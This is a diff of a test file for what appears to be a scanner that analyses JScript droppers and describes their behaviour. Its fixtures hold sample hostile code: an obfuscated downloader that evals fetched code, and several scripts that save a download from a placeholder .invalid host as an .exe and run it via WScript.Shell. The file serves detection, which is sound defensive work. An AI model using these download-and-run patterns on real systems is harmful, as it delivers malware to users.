@@ -220,18 +220,21 @@ test('self: a file that is not ASCII is not read as text (the code page is not k
 
 // ── The finding and the report ────────────────────────────────────────────
 
-test('finding: the statement is a high detection row of its own and the finding\'s hint; behaviour rides on it', async () => {
+test('finding: the statement is a high detection row of its own and the finding\'s hint; the behaviour is a stub for the file', async () => {
   const src = "function k(s) { var o = ''; for (var i = 0; i < s.length; i++) o += String.fromCharCode(s.charCodeAt(i) - 1); return o; }\n"
     + "var x = new ActiveXObject(k('NTYNM3/YNMIUUQ')); x.open('GET', k('iuuq;00em/fybnqmf/jowbmje0b'), false); x.send(); eval(x.responseText);";
-  const f = evalFinding(await scan(src));
+  const all = await scan(src);
+  const f = evalFinding(all);
   assert.ok(f, 'a finding');
   assert.equal(f.severity, 'high');
   const row = f.iocs.find(i => i.type === PATTERN);
   assert.equal(row.url, 'Download and run: the answer to GET http://dl.example.invalid/a is run as code (eval)');
   assert.equal(row.severity, 'high');
   assert.match(f.hint, /^Download and run: /);
-  assert.equal(f._behaviour.effects[0].kind, 'net');
-  assert.deepEqual(plain(f._behaviour.statements), ['the answer to GET http://dl.example.invalid/a is run as code (eval)']);
+  const stub = all.find(x => x && x.encoding === 'script-behaviour');
+  assert.ok(stub && stub._detectionOnly);
+  assert.equal(stub._behaviour.effects[0].kind, 'net');
+  assert.deepEqual(plain(stub._behaviour.statements), ['the answer to GET http://dl.example.invalid/a is run as code (eval)']);
 });
 
 test('finding: a plain dropper that says what it does in plain text still gets the statement', async () => {
@@ -240,16 +243,24 @@ test('finding: a plain dropper that says what it does in plain text still gets t
   assert.ok(f.iocs.some(i => i.type === PATTERN && /^Download and run: /.test(i.url)));
 });
 
-test('finding: a fetch alone gives no detection row', async () => {
-  const f = evalFinding(await scan(XHR + 'WScript.Echo(x.responseText);'));
+test('finding: a fetch alone gives no detection row; what it does is still said', async () => {
+  const all = await scan(XHR + 'WScript.Echo(x.responseText);');
+  const f = evalFinding(all);
   assert.ok(!f || !f.iocs.some(i => i.type === PATTERN));
+  const stub = all.find(x => x && x.encoding === 'script-behaviour');
+  assert.ok(stub && stub._behaviour.effects.some(e => e.kind === 'net'));
+});
+
+test('finding: a library whose requests are only in functions nothing calls says nothing', async () => {
+  const all = await scan("function get(u, cb) { var x = new ActiveXObject('Microsoft.XMLHTTP'); x.open('GET', u, true); x.onreadystatechange = function () { cb(x.responseText); }; x.send(null); }\nvar version = '1.0';");
+  assert.ok(!all.some(x => x && x.encoding === 'script-behaviour'));
 });
 
 test('report facts: Behaviour, Next stage and Evaluation groups on the file node', () => {
   const RF = facts.loadModules(['src/constants.js', 'src/report-facts.js'], { expose: ['ReportFacts'] }).ReportFacts;
   const { r } = run(XHR + "var s = new ActiveXObject('ADODB.Stream'); s.Open(); s.Type = 1; s.Write(x.responseBody); s.SaveToFile('C:\\\\a.exe', 2); new ActiveXObject('WScript.Shell').Run('C:\\\\a.exe');");
   const b = { lang: 'js', effects: r.effects, needs: r.needs, statements: [], evaluation: { notModeled: [['host:x.y', 2]], dropped: 0 } };
-  const out = RF.collect({ encodedContent: [{ encoding: 'Base64', innerFindings: [{ encoding: 'JScript deobfuscation', _behaviour: b }] }] }, {});
+  const out = RF.collect({ scriptBehaviour: [b] }, {});
   const g = Object.fromEntries(plain(out.groups).map(x => [x.key, x]));
   assert.deepEqual(g['script.behaviour'].columns, ['What', 'Call', 'Arguments', 'Runs', 'Holds or uses']);
   assert.deepEqual(g['script.behaviour'].rows.map(x => x[0]), ['request', 'writes a file', 'runs a command']);
@@ -295,4 +306,36 @@ test('hostile: a loop that reads and writes the answer back and forth settles', 
   const { said } = run(src);
   assert.ok(Date.now() - t0 < 5000);
   assert.equal(said.length, 1);
+});
+
+test('a page\'s onload handler runs once its scripts have, as the page calls it', () => {
+  const { r } = run("function main() { new ActiveXObject('WScript.Shell').Run('cmd /c echo marker', 0); } window.onload = main;");
+  assert.equal(r.effects.length, 1);
+  assert.equal(r.effects[0].when, 'runs');
+});
+
+test('XMLHTTP calls its onreadystatechange handler when the request is sent', () => {
+  const src = "var x = new ActiveXObject('MSXML2.XMLHTTP'); x.onreadystatechange = function () { if (x.readyState == 4 && x.status == 200) { var s = new ActiveXObject('ADODB.Stream'); s.Open(); s.Type = 1; s.Write(x.responseBody); s.SaveToFile('C:\\\\t\\\\u.exe', 2); new ActiveXObject('WScript.Shell').Run('C:\\\\t\\\\u.exe'); } };\n"
+    + "x.open('GET', 'http://h.example.invalid/u', false); x.send();";
+  assert.deepEqual(run(src).said, ['the answer to GET http://h.example.invalid/u is saved to C:\\t\\u.exe and run (WScript.Shell.Run)']);
+});
+
+test('a request opened in a branch not known and sent after it is the request it may be', () => {
+  const src = "var x = new ActiveXObject('MSXML2.XMLHTTP'); if (Math.random() > 0.5) x.open('GET', 'http://a.example.invalid/1', false); else x.open('GET', 'http://b.example.invalid/2', false); x.send(); eval(x.responseText);";
+  const { r, said } = run(src);
+  assert.deepEqual(r.effects.filter(e => e.kind === 'net').map(e => e.args[1]).sort(), ['http://a.example.invalid/1', 'http://b.example.invalid/2']);
+  assert.equal(said.length, 2);
+});
+
+test('a path built twice on the same random name names the same file; a different random name does not', () => {
+  const head = XHR + "var f = new ActiveXObject('Scripting.FileSystemObject'); var d = f.GetSpecialFolder(2); var n = f.GetTempName(); var s = new ActiveXObject('ADODB.Stream'); s.Open(); s.Type = 1; s.Write(x.responseBody); s.SaveToFile(d + '\\\\' + n, 2);\n";
+  assert.equal(run(head + "new ActiveXObject('WScript.Shell').Run('cmd /c ' + d + '\\\\' + n);").said.length, 1);
+  assert.equal(run(head + "new ActiveXObject('WScript.Shell').Run('cmd /c ' + d + '\\\\' + f.GetTempName());").said.length, 0);
+  assert.equal(run(head + "new ActiveXObject('WScript.Shell').Run('cmd /c ' + d + '\\\\' + Math.random());").said.length, 0);
+});
+
+test('COM converts a string handed to a number or a boolean parameter', () => {
+  const src = "var x = new ActiveXObject('MSXML2.XMLHTTP'); x.open('GET', 'http://s.example.invalid/', '0'); x.send(); var r = x.readyState; var f = new ActiveXObject('Scripting.FileSystemObject').GetSpecialFolder('2') + '\\\\a.exe'; new ActiveXObject('WScript.Shell').Run(f);";
+  const { r } = run(src);
+  assert.equal(r.effects.find(e => e.kind === 'exec').args[0], '%TMP%\\a.exe');
 });
